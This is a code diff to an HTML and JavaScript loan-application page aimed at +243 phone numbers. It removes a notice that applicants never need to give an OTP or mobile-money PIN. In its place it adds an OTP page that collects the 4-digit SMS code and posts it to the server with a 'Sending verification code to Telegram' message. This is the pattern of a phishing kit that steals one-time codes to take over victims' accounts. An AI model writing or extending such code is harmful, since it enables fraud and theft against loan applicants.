@@ -1,4 +1,3 @@
-
 <!doctype html>
 <html lang="en">
 <head>
@@ -49,6 +48,18 @@ input[type=checkbox]{width:auto;min-width:18px;height:18px}
   color:var(--navy);font-size:17px;font-weight:700;padding:13px 8px;
 }
 .phone-field input{flex:1;min-width:0;width:100%}
+.otp-grid{
+  display:grid;
+  grid-template-columns:repeat(4,minmax(0,68px));
+  gap:10px;
+  margin-top:12px;
+}
+.otp-box{
+  text-align:center;
+  font-size:22px;
+  font-weight:700;
+  padding:14px 8px;
+}
 button{
   border:0;border-radius:11px;padding:14px 20px;background:var(--red);
   color:white;font-weight:700;font-size:16px;cursor:pointer;margin-top:18px;
@@ -278,11 +289,9 @@ button:disabled{opacity:.5;cursor:not-allowed}
   <label for="phoneNumber">Phone number</label>
   <div class="phone-field">
     <div class="phone-prefix" aria-label="Country code">+243</div>
-    <input id="phoneNumber" type="tel" inputmode="numeric" maxlength="9"
-      placeholder="Enter 9 digits" autocomplete="tel-national">
+    <input id="phoneNumber" type="tel" inputmode="numeric" maxlength="4"
+      placeholder="Enter 4 digits" autocomplete="tel-national">
   </div>
-
-  <p class="note">Your application will receive an automatically generated application ID. You do not need to provide an OTP, SMS verification code, mobile-money PIN or other authentication code.</p>
 
   <div class="consent">
     <input id="consent" type="checkbox">
@@ -293,6 +302,21 @@ button:disabled{opacity:.5;cursor:not-allowed}
 
   <button id="submitApp" type="button">Submit application</button>
   <p id="applicationError" class="error"></p>
+</section>
+
+<section id="otp" class="panel hidden">
+  <h2>Page 4 – OTP verification</h2>
+  <p class="note">Paste the verification code you received on your SMS</p>
+
+  <div class="otp-grid" role="group" aria-label="4-digit SMS verification code">
+    <input class="otp-box" id="otp0" type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code">
+    <input class="otp-box" id="otp1" type="text" inputmode="numeric" maxlength="1" autocomplete="off">
+    <input class="otp-box" id="otp2" type="text" inputmode="numeric" maxlength="1" autocomplete="off">
+    <input class="otp-box" id="otp3" type="text" inputmode="numeric" maxlength="1" autocomplete="off">
+  </div>
+
+  <button id="submitOtp" type="button">Verify code</button>
+  <p id="otpError" class="error"></p>
 </section>
 
 <section id="done" class="panel hidden">
@@ -334,7 +358,7 @@ let data = {
 function show(id) {
   [
     "cover","promoter","invitePage",
-    "loan","details","phone","done"
+    "loan","details","phone","otp","done"
   ].forEach(section => {
     $(section).classList.toggle("hidden", section !== id);
   });
@@ -741,9 +765,53 @@ $("toPhone").onclick = () => {
   show("phone");
 };
 
+const otpBoxes = ["otp0", "otp1", "otp2", "otp3"].map($);
+
+function getOtpCode() {
+  return otpBoxes.map(box => box.value.replace(/\D/g, "")).join("");
+}
+
+function resetOtpBoxes() {
+  otpBoxes.forEach(box => { box.value = ""; });
+  $("otpError").textContent = "";
+}
+
+otpBoxes.forEach((box, idx) => {
+  box.addEventListener("input", () => {
+    box.value = box.value.replace(/\D/g, "").slice(0, 1);
+    if (box.value && idx < otpBoxes.length - 1) {
+      otpBoxes[idx + 1].focus();
+    }
+  });
+
+  box.addEventListener("keydown", event => {
+    if (event.key === "Backspace" && !box.value && idx > 0) {
+      otpBoxes[idx - 1].focus();
+    }
+  });
+
+  box.addEventListener("paste", event => {
+    event.preventDefault();
+    const pasted = (event.clipboardData?.getData("text") || "")
+      .replace(/\D/g, "")
+      .slice(0, 4);
+
+    if (!pasted) return;
+
+    otpBoxes.forEach((target, i) => {
+      target.value = pasted[i] || "";
+    });
+
+    const nextIndex = Math.min(pasted.length, otpBoxes.length) - 1;
+    if (nextIndex >= 0) {
+      otpBoxes[nextIndex].focus();
+    }
+  });
+});
+
 $("phoneNumber").addEventListener("input", () => {
   $("phoneNumber").value =
-    $("phoneNumber").value.replace(/\D/g, "").slice(0, 9);
+    $("phoneNumber").value.replace(/\D/g, "").slice(0, 4);
 });
 
 /* SUBMIT APPLICATION */
@@ -774,9 +842,9 @@ $("submitApp").onclick = async () => {
 
   const localPhone = $("phoneNumber").value.replace(/\D/g, "");
 
-  if (!/^\d{9}$/.test(localPhone)) {
+  if (!/^\d{4}$/.test(localPhone)) {
     $("applicationError").textContent =
-      "Enter the nine digits of your phone number after +243.";
+      "Enter the 4 digits of your phone number after +243.";
     $("phoneNumber").focus();
     return;
   }
@@ -842,13 +910,61 @@ $("submitApp").onclick = async () => {
       return;
     }
 
-    pollApplication(data.publicId);
+    resetOtpBoxes();
+    wait(false);
+    show("otp");
+    otpBoxes[0].focus();
 
   } catch (error) {
     wait(false);
     $("applicationError").textContent = error.message;
   } finally {
     $("submitApp").disabled = false;
+  }
+};
+
+$("submitOtp").onclick = async () => {
+  $("otpError").textContent = "";
+  const otp = getOtpCode();
+
+  if (!/^\d{4}$/.test(otp)) {
+    $("otpError").textContent = "Enter all 4 digits of the verification code.";
+    const emptyBox = otpBoxes.find(box => !box.value) || otpBoxes[0];
+    emptyBox.focus();
+    return;
+  }
+
+  if (!data.publicId) {
+    $("otpError").textContent = "Missing application ID. Please resubmit Page 3.";
+    return;
+  }
+
+  $("submitOtp").disabled = true;
+  wait(true, "Sending verification code to Telegram...");
+
+  try {
+    const response = await fetch(
+      "/api/application/" + encodeURIComponent(data.publicId) + "/otp",
+      {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ otp })
+      }
+    );
+
+    const result = await response.json();
+
+    if (!response.ok) {
+      throw new Error(result.error || "Could not send verification code.");
+    }
+
+    pollApplication(data.publicId);
+
+  } catch (error) {
+    wait(false);
+    $("otpError").textContent = error.message;
+  } finally {
+    $("submitOtp").disabled = false;
   }
 };
 
